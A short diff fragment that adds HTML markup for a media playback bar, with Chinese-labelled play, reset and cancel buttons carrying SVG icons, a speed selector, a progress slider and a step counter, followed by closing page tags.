+  <!-- ───────────────────  PLAYBACK BAR  ─────────────────── -->
+  <div class="pb">
+    <div class="pb-in">
+      <button class="btn outline"><svg viewBox="0 0 24 24" fill="currentColor"><path d="M8 5v14l11-7z"/></svg>播放</button>
+      <button class="btn ghost"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 12a9 9 0 1 0 3-6.7L3 8M3 3v5h5"/></svg>重置</button>
+      <button class="btn destructive"><svg viewBox="0 0 24 24" fill="currentColor"><rect x="6" y="6" width="12" height="12"/></svg>取消</button>
+      <select class="sel"><option>1x</option><option>0.5x</option><option>2x</option><option>4x</option></select>
+      <div class="slider"><div class="fill"></div><div class="thumb"></div></div>
+      <span class="pb-cnt">14 / 19</span>
+    </div>
+  </div>
+</div>
+
+</body>
+</html>
